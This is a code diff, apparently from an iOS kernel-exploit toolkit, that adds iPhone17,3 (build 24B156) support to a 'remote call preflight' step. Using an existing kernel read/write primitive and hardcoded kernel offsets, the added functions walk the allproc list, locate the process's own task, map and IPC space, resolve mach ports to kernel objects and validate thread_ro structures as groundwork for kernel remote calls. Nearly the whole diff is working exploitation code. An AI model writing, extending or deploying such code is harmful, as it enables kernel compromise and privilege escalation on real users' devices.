@@ -1,6 +1,7 @@
 #import "preflight.h"
 
 #import "offsets_24b156.h"
+#import "offsets_iphone17_3_24b156.h"
 
 #import <mach/mach.h>
 #import <stdarg.h>
@@ -74,13 +75,190 @@ static BOOL RCIsKernelPointer(uint64_t value) {
         (value & 0xffffff8000000000ULL) == 0xffffff8000000000ULL;
 }
 
+static uint64_t RCDecodeIPCEntryTable(uint64_t raw);
+
+static BOOL RCIsIPhone17_3_24B156(void) {
+    return [[RCSysctlString("hw.machine") lowercaseString]
+                isEqualToString:@"iphone17,3"] &&
+           [RCSysctlString("kern.osversion") isEqualToString:@"24B156"];
+}
+
 BOOL krw_remotecall_preflight_is_supported(void) {
     // offsets_24b156.h is an iPad16,1 database, not a build-wide table.
-    // A build-only gate admitted iPhone12,1 and dereferenced the iPad allproc
-    // address after an otherwise successful H11 KRW proof.
-    return [[RCSysctlString("hw.machine") lowercaseString]
-                isEqualToString:@"ipad16,1"] &&
-           [RCSysctlString("kern.osversion") isEqualToString:@"24B156"];
+    // The iPhone17,3 profile is kept separate below.
+    return (RCIsIPhone17_3_24B156() ||
+            ([[RCSysctlString("hw.machine") lowercaseString]
+                 isEqualToString:@"ipad16,1"] &&
+             [RCSysctlString("kern.osversion") isEqualToString:@"24B156"]));
+}
+
+static BOOL RCFindPhone17_3ProcAtHead(uint64_t headAddress, pid_t wanted,
+                                      uint64_t *found, NSError **error,
+                                      krw_log_block_t logger) {
+    const KRWPhone17_3_24B156PreflightOffsets *o =
+        &kKRWPhone17_3_24B156PreflightOffsets;
+    uint64_t raw = 0;
+    if (!RCRead64(headAddress, &raw, error, @"allproc.lh_first")) return NO;
+    uint64_t proc = RCCanonicalize39(raw);
+
+    for (unsigned i = 0; i < 64 && RCIsKernelPointer(proc); ++i) {
+        uint32_t pid = UINT32_MAX;
+        if (!RCRead32(proc + o->proc_pid, &pid, error, @"proc.p_pid")) {
+            return NO;
+        }
+        RCLog(logger, @"RC H17 PROC scan=%u pid=%u proc=0x%016llx", i,
+              pid, proc);
+        if (pid == (uint32_t)wanted) {
+            *found = proc;
+            return YES;
+        }
+        if (!RCRead64(proc + o->proc_list_next, &raw, error,
+                      @"proc.p_list.le_next")) return NO;
+        proc = RCCanonicalize39(raw);
+    }
+    return RCFail(error, 30, [NSString stringWithFormat:
+        @"PID %d was not found near iPhone17,3 allproc head", wanted]);
+}
+
+static BOOL RCPhone17_3ReadIPCEntryTable(uint64_t space, uint64_t *tableOut,
+                                         NSError **error) {
+    const KRWPhone17_3_24B156PreflightOffsets *o =
+        &kKRWPhone17_3_24B156PreflightOffsets;
+    uint64_t rawTable = 0;
+    if (!RCRead64(space + o->ipc_space_table, &rawTable, error,
+                  @"task.itk_space.is_table")) return NO;
+    uint64_t table = RCDecodeIPCEntryTable(rawTable);
+    if (!RCIsKernelPointer(table)) {
+        return RCFail(error, 31, [NSString stringWithFormat:
+            @"decoded invalid iPhone17,3 IPC table 0x%016llx",
+            table]);
+    }
+    *tableOut = table;
+    return YES;
+}
+
+static BOOL RCPhone17_3ResolvePort(uint64_t table, mach_port_name_t name,
+                                   uint64_t *kobject, NSError **error,
+                                   krw_log_block_t logger, NSString *label) {
+    const KRWPhone17_3_24B156PreflightOffsets *o =
+        &kKRWPhone17_3_24B156PreflightOffsets;
+    uint64_t index = (uint64_t)name >> 8;
+    if (index > (UINT64_MAX - table) / o->ipc_entry_size) {
+        return RCFail(error, 32, @"iPhone17,3 IPC entry index overflow");
+    }
+    uint64_t entry = table + index * o->ipc_entry_size;
+    uint64_t rawObject = 0;
+    if (!RCRead64(entry + o->ipc_entry_object, &rawObject, error,
+                  @"ipc_entry.ie_object")) return NO;
+    uint64_t object = RCCanonicalize39(rawObject);
+    if (!RCIsKernelPointer(object)) {
+        return RCFail(error, 33, @"iPhone17,3 IPC entry object was invalid");
+    }
+
+    uint64_t rawKobject = 0;
+    if (!RCRead64(object + o->ipc_port_kobject, &rawKobject, error,
+                  @"ipc_port.ip_kobject")) return NO;
+    uint64_t resolved = RCCanonicalize39(rawKobject);
+    if (!RCIsKernelPointer(resolved)) {
+        return RCFail(error, 34, @"iPhone17,3 IPC kobject was invalid");
+    }
+
+    RCLog(logger,
+          @"RC H17 PORT label=%@ name=0x%x kobject=0x%016llx",
+          label, name, resolved);
+    if (kobject) *kobject = resolved;
+    return YES;
+}
+
+static BOOL RCPhone17_3TROPreflight(KRWRemoteCallObjects *objects,
+                                    krw_log_block_t logger,
+                                    NSError **error) {
+    const KRWPhone17_3_24B156PreflightOffsets *o =
+        &kKRWPhone17_3_24B156PreflightOffsets;
+    KRWInfo info = krw_info();
+    RCLog(logger, @"RC H17 TRO PREFLIGHT begin slide=0x%016llx",
+          info.kernelSlide);
+
+    uint64_t allproc = o->allproc + info.kernelSlide;
+    uint64_t selfProc = 0;
+    if (!RCFindPhone17_3ProcAtHead(allproc, getpid(), &selfProc,
+                                   error, logger)) return NO;
+
+    uint64_t raw = 0;
+    if (!RCRead64(selfProc + o->proc_task, &raw, error,
+                  @"proc.task")) return NO;
+    uint64_t selfTask = RCCanonicalize39(raw);
+    if (!RCIsKernelPointer(selfTask)) {
+        return RCFail(error, 35, @"iPhone17,3 proc.task was invalid");
+    }
+    if (!RCRead64(selfTask + o->task_map, &raw, error, @"task.map")) {
+        return NO;
+    }
+    uint64_t selfMap = RCCanonicalize39(raw);
+    if (!RCIsKernelPointer(selfMap)) {
+        return RCFail(error, 36, @"iPhone17,3 task.map was invalid");
+    }
+    if (!RCRead64(selfTask + o->task_itk_space, &raw, error,
+                  @"task.itk_space")) return NO;
+    uint64_t selfSpace = RCCanonicalize39(raw);
+    if (!RCIsKernelPointer(selfSpace)) {
+        return RCFail(error, 37, @"iPhone17,3 task.itk_space was invalid");
+    }
+
+    uint64_t ipcTable = 0;
+    if (!RCPhone17_3ReadIPCEntryTable(selfSpace, &ipcTable, error)) return NO;
+
+    uint64_t taskKobject = 0;
+    if (!RCPhone17_3ResolvePort(ipcTable, mach_task_self(), &taskKobject,
+                                error, logger, @"task-self")) return NO;
+    if (taskKobject != selfTask) {
+        return RCFail(error, 38, @"iPhone17,3 task port did not match proc.task");
+    }
+
+    mach_port_t threadPort = mach_thread_self();
+    uint64_t selfThread = 0;
+    BOOL threadOK = RCPhone17_3ResolvePort(ipcTable, threadPort, &selfThread,
+                                           error, logger, @"current-thread");
+    mach_port_deallocate(mach_task_self(), threadPort);
+    if (!threadOK) return NO;
+
+    if (!RCRead64(selfThread + o->thread_t_tro, &raw, error,
+                  @"thread.t_tro")) return NO;
+    uint64_t tro = RCCanonicalize39(raw);
+    if (!RCIsKernelPointer(tro)) {
+        return RCFail(error, 39, @"iPhone17,3 thread.t_tro was invalid");
+    }
+
+    uint64_t owner = 0;
+    if (!RCRead64(tro, &owner, error, @"thread_ro.owner")) return NO;
+    owner = RCCanonicalize39(owner);
+    if (owner != selfThread) {
+        return RCFail(error, 40, @"thread_ro owner did not match current thread");
+    }
+    if (!RCRead64(tro + o->thread_ro_task, &raw, error,
+                  @"thread_ro.task")) return NO;
+    uint64_t troTask = RCCanonicalize39(raw);
+    if (troTask != selfTask) {
+        return RCFail(error, 41, @"thread_ro task did not match proc.task");
+    }
+    if (!RCRead64(tro + o->thread_ro_proc, &raw, error,
+                  @"thread_ro.proc")) return NO;
+    uint64_t troProc = RCCanonicalize39(raw);
+    if (troProc != selfProc) {
+        return RCFail(error, 42, @"thread_ro proc did not match self proc");
+    }
+
+    RCLog(logger,
+          @"RC H17 TRO PREFLIGHT PASS thread=0x%016llx tro=0x%016llx proc=0x%016llx task=0x%016llx offset=0x%x",
+          selfThread, tro, selfProc, selfTask, o->thread_t_tro);
+    if (objects) {
+        objects->selfProc = selfProc;
+        objects->selfTask = selfTask;
+        objects->selfMap = selfMap;
+        objects->selfSpace = selfSpace;
+        objects->selfThread = selfThread;
+    }
+    return YES;
 }
 
 /* Exact decode observed in mach_port_space_info at
@@ -201,6 +379,10 @@ BOOL krw_remotecall_preflight(KRWRemoteCallObjects *objects,
     }
     if (!krw_is_ready()) {
         return RCFail(error, 2, @"KRW is not initialized");
+    }
+
+    if (RCIsIPhone17_3_24B156()) {
+        return RCPhone17_3TROPreflight(objects, logger, error);
     }
 
     const KRWRemoteCallOffsets *o = &kKRWRemoteCallOffsets24B156;
